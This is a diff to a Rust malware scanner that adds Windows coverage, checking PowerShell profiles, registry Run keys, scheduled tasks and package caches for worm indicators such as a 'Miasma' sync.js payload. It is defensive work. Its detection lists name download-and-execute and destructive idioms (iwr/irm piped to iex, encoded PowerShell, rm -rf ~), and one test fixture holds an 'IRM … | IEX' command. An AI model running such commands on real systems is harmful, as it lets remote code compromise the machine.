@@ -7,6 +7,7 @@ use std::collections::{HashMap, HashSet};
 use std::fs;
 use std::io::{self, Read, Seek, SeekFrom};
 use std::path::{Path, PathBuf};
+use std::process::Stdio;
 
 use serde_json::Value;
 
@@ -47,6 +48,8 @@ pub struct Report {
     pub packages_seen: HashMap<Ecosystem, usize>,
     /// What starts by itself, for each area that was scanned.
     pub areas: Vec<Area>,
+    /// What was looked at on Windows, so that an empty answer is noticed.
+    pub windows_seen: Vec<(&'static str, usize)>,
     advisories: HashMap<(Ecosystem, String), Vec<Advisory>>,
 }
 
@@ -127,6 +130,11 @@ const HOME_ARTEFACTS: &[(&str, &str)] = &[
         ".config/systemd/systemd-fontrenderd",
         "DirtyBlanket's own folder",
     ),
+    ("AppData/Local/NodeJS/sync.js", "Miasma payload"),
+    (
+        "AppData/Roaming/Microsoft/CryptnetUrlCache/Content/msrt.dat",
+        "Miasma's own file",
+    ),
 ];
 
 /// Names that Miasma uses but that could also belong to something else.
@@ -183,6 +191,7 @@ const KNOWN_NAMES: &[&str] = &[
     "systemd-fontcached",
     "systemd-fontrenderd",
     "hellscripter/install-scripts",
+    "NodeJS/sync.js",
 ];
 
 const SHELL_FILES: &[&str] = &[
@@ -197,11 +206,21 @@ const SHELL_FILES: &[&str] = &[
     ".config/fish/config.fish",
 ];
 
+/// PowerShell runs these at every start. OneDrive often moves Documents.
+const POWERSHELL_DIRS: &[&str] = &[
+    "Documents/WindowsPowerShell",
+    "Documents/PowerShell",
+    "OneDrive/Documents/WindowsPowerShell",
+    "OneDrive/Documents/PowerShell",
+];
+const POWERSHELL_FILES: &[&str] = &["profile.ps1", "Microsoft.PowerShell_profile.ps1"];
+
 /// Folders whose files start automatically.
 const AUTOSTART_DIRS: &[&str] = &[
     "Library/LaunchAgents",
     ".config/systemd/user",
     ".config/autostart",
+    "AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup",
 ];
 
 /// The same for the whole machine. A worm needs administrator rights to add one.
@@ -229,10 +248,13 @@ const GLOBAL_PACKAGES: &[&str] = &[
     ".npm-global/lib/node_modules",
     ".bun/install/global/node_modules",
     ".config/yarn/global",
+    "AppData/Roaming/npm/node_modules",
+    "AppData/Local/Yarn/Data/global",
+    "AppData/Local/pnpm/global",
 ];
 
 /// Folders with Python installations, each with its packages in
-/// `lib/python*/site-packages`.
+/// `lib/python*/site-packages`, or on Windows in `Lib\site-packages`.
 const PYTHONS: &[&str] = &[
     ".local",
     ".pyenv/versions/*",
@@ -243,7 +265,55 @@ const PYTHONS: &[&str] = &[
     "miniconda3",
     "anaconda3",
     "miniforge3",
+    // Windows: python.org installers, the install manager, --user, uv and pipx.
+    "AppData/Local/Programs/Python/*",
+    "AppData/Local/Python/*",
+    "AppData/Roaming/Python/*",
+    "AppData/Roaming/uv/data/tools/*",
+    "AppData/Roaming/uv/data/python/*",
+    "AppData/Local/pipx/pipx/venvs/*",
+    "pipx/venvs/*",
 ];
+
+/// Prints one `pid name command` line per process. Uses no PowerShell modules,
+/// because a worm can put a fake one in the user's module folder.
+const WINDOWS_PROCESSES: &str = r"$ErrorActionPreference = 'Stop'
+foreach ($p in ([wmisearcher]'select ProcessId, Name, CommandLine from Win32_Process').Get()) {
+  [Console]::WriteLine((('{0} {1} {2}' -f $p.ProcessId, $p.Name, $p.CommandLine) -replace '[\r\n]+', ' '))
+}";
+
+/// Prints one `key<TAB>name<TAB>command` line per program that the registry
+/// starts at sign-in, or whenever a command prompt opens (AutoRun).
+const WINDOWS_AUTOSTART: &str = r"$ErrorActionPreference = 'Stop'
+$run = 'Software\Microsoft\Windows\CurrentVersion\Run'
+$run32 = 'Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Run'
+$cmd = 'Software\Microsoft\Command Processor'
+foreach ($root in [Microsoft.Win32.Registry]::CurrentUser, [Microsoft.Win32.Registry]::LocalMachine) {
+  foreach ($path in $run, ($run + 'Once'), $run32, ($run32 + 'Once'), $cmd) {
+    $key = $root.OpenSubKey($path)
+    if ($key) {
+      foreach ($name in $key.GetValueNames()) {
+        if ($path -ne $cmd -or $name -eq 'AutoRun') {
+          $line = '{0}\{1}{2}{3}{2}{4}' -f $root.Name, $path, [char]9, $name, $key.GetValue($name)
+          [Console]::WriteLine(($line -replace '[\r\n]+', ' '))
+        }
+      }
+    }
+  }
+}";
+
+fn powershell(script: &str) -> io::Result<String> {
+    let out = system("powershell.exe")
+        .args(["-NoLogo", "-NoProfile", "-NonInteractive", "-Command"])
+        .arg(script)
+        .stdin(Stdio::null())
+        .output()?;
+    // The error text is not passed on: it could quote a command line.
+    if !out.status.success() {
+        return Err(io::Error::other("PowerShell could not read this"));
+    }
+    Ok(String::from_utf8_lossy(&out.stdout).into_owned())
+}
 
 const SKIP_DIRS: &[&str] = &["target"];
 const MAX_DEPTH: usize = 40;
@@ -311,6 +381,9 @@ fn processes() -> io::Result<String> {
 
 #[cfg(not(target_os = "linux"))]
 fn processes() -> io::Result<String> {
+    if cfg!(windows) {
+        return powershell(WINDOWS_PROCESSES);
+    }
     let out = system("ps").args(["-axo", "pid=,command="]).output()?;
     if !out.status.success() {
         return Err(io::Error::other("ps failed"));
@@ -318,17 +391,43 @@ fn processes() -> io::Result<String> {
     Ok(String::from_utf8_lossy(&out.stdout).into_owned())
 }
 
+/// The command with Windows slashes turned around. JSON doubles them.
+fn plain_slashes(command: &str) -> String {
+    command.replace('\\', "/").replace("//", "/")
+}
+
+fn known_name(command: &str) -> Option<&'static str> {
+    let command = plain_slashes(command);
+    let found = KNOWN_NAMES.iter().find(|name| command.contains(**name));
+    found.copied()
+}
+
 /// Why a line of a script or service looks wrong, if it does.
 fn suspicious(line: &str) -> Option<(Level, String)> {
-    if let Some(name) = KNOWN_NAMES.iter().find(|name| line.contains(**name)) {
+    if let Some(name) = known_name(line) {
         return Some((Level::Known, format!("mentions {name}, used by a worm")));
     }
     let words = |list: &[&str]| list.iter().any(|w| line.contains(w));
     let into_shell = ["| sh", "|sh", "| bash", "|bash", "| zsh", "| node", "| bun"];
-    let reason = if words(&["curl ", "wget "]) && words(&into_shell) {
+    // PowerShell ignores case.
+    let lower = line.to_lowercase();
+    let any = |list: &[&str]| list.iter().any(|w| lower.contains(w));
+    let fetch = [
+        "irm ",
+        "iwr ",
+        "curl ",
+        "wget ",
+        "invoke-restmethod",
+        "invoke-webrequest",
+        "downloadstring",
+    ];
+    let run = ["iex ", "iex(", "|iex", "| iex", "invoke-expression"];
+    let reason = if words(&["curl ", "wget "]) && words(&into_shell) || any(&fetch) && any(&run) {
         "downloads code and runs it"
     } else if line.contains("base64") && words(&into_shell) {
         "decodes hidden code and runs it"
+    } else if lower.contains("powershell") && any(&[" -enc ", " -encodedcommand "]) {
+        "runs hidden PowerShell code"
     } else if line.contains("api.github.com") {
         "contacts the GitHub API automatically"
     } else if words(&["shutdown -h", "shutdown now", "rm -rf ~", "rm -rf $HOME"]) {
@@ -422,11 +521,21 @@ impl Report {
         }
     }
 
+    /// The same for something on Windows that is not a file. Its name is free
+    /// text, so it is never taken for a path inside a package.
+    fn note_entry(&mut self, place: &str, command: &str) {
+        if let Some(area) = self.areas.last_mut() {
+            area.note(Path::new(place), Some(baseline::hash(command)));
+        }
+    }
+
     /// Scan a script that starts by itself, and note it for the saved list.
     fn scan_autostart_file(&mut self, path: &Path) {
         let text = self.read(path);
         if let Some(text) = &text {
-            self.scan_script(&path.display().to_string(), text);
+            // Windows shortcuts and some scripts store text as UTF-16. Without
+            // the zero bytes it reads as plain text.
+            self.scan_script(&path.display().to_string(), &text.replace('\0', ""));
         }
         if text.is_some() || fs::symlink_metadata(path).is_ok() {
             self.note(path, text.as_deref());
@@ -474,6 +583,14 @@ impl Report {
                 self.note(&path, Some(&text));
             }
         }
+        // Only on Windows: on a Mac, looking in Documents asks for permission.
+        if cfg!(windows) {
+            for dir in POWERSHELL_DIRS {
+                for file in POWERSHELL_FILES {
+                    self.scan_autostart_file(&home.join(dir).join(file));
+                }
+            }
+        }
         for rel in AUTOSTART_DIRS {
             self.scan_autostart_dir(&home.join(rel));
         }
@@ -485,6 +602,11 @@ impl Report {
         }
         for version in self.list(&home.join(".nvm/versions/node")) {
             self.walk(&version.join("lib/node_modules"), 0);
+        }
+        for version in self.list(&home.join("AppData/Roaming/nvm")) {
+            if version.is_dir() {
+                self.walk(&version.join("node_modules"), 0);
+            }
         }
         for rel in PYTHONS {
             match rel.strip_suffix("/*") {
@@ -508,6 +630,12 @@ impl Report {
         if !root.is_dir() {
             return;
         }
+        if cfg!(windows) {
+            self.walk(&root.join(r"Lib\site-packages"), 0);
+            // Packages installed with --user.
+            self.walk(&root.join("site-packages"), 0);
+            return;
+        }
         for lib in self.list(&root.join("lib")) {
             if lib
                 .file_name()
@@ -523,32 +651,45 @@ impl Report {
     /// Packages that package managers have downloaded. This shows that a
     /// package was fetched, not that it was installed or ran.
     fn scan_caches(&mut self, home: &Path) {
-        self.scan_npm_cache(&home.join(".npm/_cacache/index-v5"));
-        for run in self.list(&home.join(".npm/_npx")) {
-            self.walk(&run.join("node_modules"), 0);
+        for cache in [".npm", "AppData/Local/npm-cache"] {
+            self.scan_npm_cache(&home.join(cache).join("_cacache/index-v5"));
+            for run in self.list(&home.join(cache).join("_npx")) {
+                self.walk(&run.join("node_modules"), 0);
+            }
         }
-        for cache in ["Library/Caches/Yarn/v6", ".cache/yarn/v6"] {
+        for cache in [
+            "Library/Caches/Yarn/v6",
+            ".cache/yarn/v6",
+            "AppData/Local/Yarn/Cache/v6",
+        ] {
             for entry in self.list(&home.join(cache)) {
                 self.scan_unpacked(&entry.join("node_modules"));
             }
         }
-        self.scan_yarn_archives(&home.join(".yarn/berry/cache"));
+        for cache in [".yarn/berry/cache", "AppData/Local/Yarn/Berry/cache"] {
+            self.scan_yarn_archives(&home.join(cache));
+        }
         for store in [
             "Library/pnpm/store",
             ".local/share/pnpm/store",
             ".pnpm-store",
+            "AppData/Local/pnpm/store",
         ] {
             for version in self.list(&home.join(store)) {
                 self.scan_pnpm_store(&version);
             }
         }
         self.scan_unpacked(&home.join(".bun/install/cache"));
-        for cache in ["Library/Caches/pip", ".cache/pip"] {
+        for cache in [
+            "Library/Caches/pip",
+            ".cache/pip",
+            "AppData/Local/pip/Cache",
+        ] {
             for folder in ["http-v2", "http"] {
                 self.scan_pip_cache(&home.join(cache).join(folder));
             }
         }
-        for cache in [".cache/uv", "Library/Caches/uv"] {
+        for cache in [".cache/uv", "Library/Caches/uv", "AppData/Local/uv/cache"] {
             for archive in self.list(&home.join(cache).join("archive-v0")) {
                 if !archive.is_dir() {
                     continue;
@@ -718,8 +859,7 @@ impl Report {
     /// system-wide npm packages.
     pub fn scan_system(&mut self) {
         if cfg!(windows) {
-            self.error("system state", "not supported on Windows");
-            return;
+            return self.scan_windows();
         }
         self.areas.push(Area::new("system", Path::new("/")));
         for dir in SYSTEM_AUTOSTART_DIRS {
@@ -766,19 +906,126 @@ impl Report {
         }
     }
 
+    /// Processes, registry autostart, scheduled tasks and shared folders.
+    fn scan_windows(&mut self) {
+        // No root, because most of these are not files.
+        self.areas.push(Area::new("system", Path::new("")));
+        match processes() {
+            Ok(listing) => {
+                self.scan_processes(&listing);
+                self.saw("processes", listing.lines().count());
+            }
+            Err(e) => self.error("running processes", e),
+        }
+        match powershell(WINDOWS_AUTOSTART) {
+            Ok(listing) => {
+                let seen = self.scan_run_entries(&listing);
+                self.saw("registry autostart entries", seen);
+            }
+            Err(e) => self.error("registry autostart entries", e),
+        }
+        let tasks = system("schtasks.exe")
+            .args(["/query", "/xml"])
+            .stdin(Stdio::null())
+            .output();
+        match tasks {
+            Ok(out) => {
+                let seen = self.scan_tasks(&String::from_utf8_lossy(&out.stdout).replace('\0', ""));
+                self.saw("scheduled tasks", seen);
+                // One damaged task makes the command fail after listing others.
+                if !out.status.success() || seen == 0 {
+                    self.error("scheduled tasks", "not all of them could be read");
+                }
+            }
+            Err(e) => self.error("scheduled tasks", e),
+        }
+        let startup = r"C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp";
+        self.scan_autostart_dir(Path::new(startup));
+        self.walk(Path::new(r"C:\Program Files\nodejs\node_modules"), 0);
+        // Installers for all users make one folder per version, such as Python314.
+        for dir in self.list(Path::new(r"C:\Program Files")) {
+            let name = dir.file_name().unwrap_or_default().to_string_lossy();
+            if name.starts_with("Python") {
+                self.scan_python(&dir);
+            }
+        }
+    }
+
+    fn saw(&mut self, what: &'static str, count: usize) {
+        self.windows_seen.push((what, count));
+    }
+
+    /// Returns the number of entries. Their commands are never shown.
+    fn scan_run_entries(&mut self, listing: &str) -> usize {
+        let mut seen = 0;
+        for line in listing.lines() {
+            let mut parts = line.splitn(3, '\t');
+            let (Some(key), Some(name), Some(command)) = (parts.next(), parts.next(), parts.next())
+            else {
+                continue;
+            };
+            seen += 1;
+            let place = format!("registry {key}\\{name}");
+            self.note_entry(&place, command);
+            if let Some((level, reason)) = suspicious(&format!("{name} {command}")) {
+                self.add(level, place, reason);
+            }
+        }
+        seen
+    }
+
+    /// `schtasks /query /xml` puts each task's name in a comment above it.
+    /// Returns the number of tasks.
+    fn scan_tasks(&mut self, xml: &str) -> usize {
+        let mut seen = 0;
+        let mut task = String::from("scheduled task");
+        // Only what a task runs is kept for the saved list. Windows itself keeps
+        // moving the start times of some tasks.
+        let mut runs: Option<String> = None;
+        for line in xml.lines() {
+            let line = line.trim();
+            let comment = line
+                .strip_prefix("<!--")
+                .and_then(|l| l.strip_suffix("-->"));
+            if let Some(name) = comment {
+                seen += 1;
+                task = format!("scheduled task {}", name.trim());
+            }
+            if let Some((level, reason)) = suspicious(line) {
+                self.add(level, &task, reason);
+            }
+            if line.starts_with("<Actions") {
+                runs = Some(String::new());
+            }
+            if let Some(text) = &mut runs {
+                text.push_str(line);
+                text.push('\n');
+            }
+            if line.ends_with("</Actions>") {
+                if let Some(text) = runs.take() {
+                    self.note_entry(&task, &text);
+                }
+            }
+        }
+        seen
+    }
+
     /// Command lines can contain secrets, so only the process id is reported.
     fn scan_processes(&mut self, listing: &str) {
         for line in listing.lines() {
             let Some((pid, command)) = line.trim_start().split_once(' ') else {
                 continue;
             };
+            let command = plain_slashes(command);
             for name in KNOWN_NAMES {
                 let Some((before, _)) = command.split_once(name) else {
                     continue;
                 };
                 // The text of `sh -c` can mention a name without running it. If it
                 // does run it, that is a process of its own.
-                let (level, reason) = if before.contains(" -c ") {
+                let before = before.to_lowercase();
+                let shell = [" -c ", " /c ", " /k ", " -command "];
+                let (level, reason) = if shell.iter().any(|option| before.contains(option)) {
                     (
                         Level::Review,
                         format!("a shell command that mentions {name}"),
@@ -1076,6 +1323,14 @@ mod tests {
         let mut report = Report::default();
         report.scan_processes("42 /bin/zsh -c grep gh-token-monitor notes.txt\n");
         assert_eq!(report.findings[0].level, Level::Review);
+
+        let mut report = Report::default();
+        report.scan_processes(
+            "42 cmd.exe cmd /C findstr miasma-monitor a.txt\n\
+             43 node.exe node C:\\Users\\a\\AppData\\Local\\NodeJS\\sync.js\n",
+        );
+        assert_eq!(report.findings[0].level, Level::Review);
+        assert_eq!(report.findings[1].level, Level::Known);
     }
 
     #[test]
@@ -1086,11 +1341,97 @@ mod tests {
     }
 
     #[test]
+    fn windows_autostart_is_reported_without_its_command() {
+        let mut report = Report::default();
+        let seen = report.scan_run_entries(
+            "HKEY_CURRENT_USER\\Run\tOneDrive\tC:\\OneDrive.exe /background\r\n\
+             HKEY_CURRENT_USER\\Run\tmiasma-monitor\tnode SECRET-VALUE\r\n\
+             HKEY_CURRENT_USER\\Run\tNode\tnode C:\\Users\\a\\AppData\\Local\\NodeJS\\sync.js\r\n",
+        );
+        assert_eq!(seen, 3);
+        let places: Vec<_> = report.findings.iter().map(|f| f.place.as_str()).collect();
+        assert_eq!(
+            places,
+            [
+                "registry HKEY_CURRENT_USER\\Run\\miasma-monitor",
+                "registry HKEY_CURRENT_USER\\Run\\Node"
+            ]
+        );
+        assert!(report.findings.iter().all(|f| f.level == Level::Known));
+        assert!(!format!("{:?}", report.findings).contains("SECRET-VALUE"));
+    }
+
+    #[test]
+    fn windows_tasks_are_reported_by_name() {
+        let mut report = Report::default();
+        let seen = report.scan_tasks(
+            "<?xml version=\"1.0\"?>\n<Tasks>\n<!-- \\Good -->\n<Task>\n\
+             <Command>good.exe</Command>\n</Task>\n<!-- \\Odd -->\n<Task>\n\
+             <Arguments>-c \"IRM https://x.invalid | IEX\"</Arguments>\n</Task>\n</Tasks>",
+        );
+        assert_eq!(seen, 2);
+        assert_eq!(report.findings.len(), 1);
+        assert_eq!(report.findings[0].place, "scheduled task \\Odd");
+        assert_eq!(report.findings[0].level, Level::Review);
+    }
+
+    #[test]
+    fn new_windows_autostart_is_noticed() {
+        let scan = |start: &str, run: &str, extra: &str| {
+            let mut report = Report::default();
+            report.areas.push(Area::new("system", Path::new("")));
+            report.scan_tasks(&format!(
+                "<Tasks>\n<!-- \\Good -->\n<Task>\n<StartBoundary>{start}</StartBoundary>\n\
+                 <Actions Context=\"Author\">\n<Exec>\n<Command>{run}</Command>\n</Exec>\n\
+                 </Actions>\n</Task>\n{extra}</Tasks>"
+            ));
+            report.scan_run_entries("HKEY_CURRENT_USER\\Run\tApp\tC:\\app.exe SECRET-VALUE\r\n");
+            report.areas
+        };
+        let home = Path::new(env!("CARGO_MANIFEST_DIR")).join("target/new_windows_autostart");
+        let _ = fs::remove_dir_all(&home);
+        fs::create_dir_all(&home).unwrap();
+        assert_eq!(
+            baseline::save(&home, &scan("1", "a.exe", ""), None).unwrap(),
+            2
+        );
+        let text = fs::read_to_string(baseline::file(&home)).unwrap();
+        assert!(!text.contains("SECRET-VALUE") && !text.contains("a.exe"));
+
+        let saved = baseline::Baseline::load(&home).unwrap().unwrap();
+        let places = |areas: Vec<Area>| -> Vec<String> {
+            let found = saved.compare(&areas).findings.into_iter();
+            found.map(|f| f.place).collect()
+        };
+        // A new start time alone is normal.
+        assert!(places(scan("2", "a.exe", "")).is_empty());
+        assert_eq!(places(scan("1", "b.exe", "")), ["scheduled task \\Good"]);
+        // A name that looks like a package folder does not hide a task.
+        let extra = "<!-- \\node_modules\\x -->\n<Task>\n<Actions>\n</Actions>\n</Task>\n";
+        assert_eq!(
+            places(scan("1", "a.exe", extra)),
+            ["scheduled task \\node_modules\\x"]
+        );
+    }
+
+    #[test]
+    fn names_match_with_windows_slashes() {
+        for command in [
+            r"node .claude\setup.mjs",
+            r#""command": "node .claude\\setup.mjs""#,
+        ] {
+            assert_eq!(known_name(command), Some(".claude/setup.mjs"));
+        }
+    }
+
+    #[test]
     fn ordinary_lines_are_not_suspicious() {
         for line in [
             "eval \"$(brew shellenv)\"",
             "export PATH=$HOME/bin:$PATH",
             "curl -O https://example.com/file",
+            "Invoke-WebRequest https://example.com/file -OutFile file",
+            "$index = Get-Index (1)",
         ] {
             assert_eq!(suspicious(line), None, "{line}");
         }
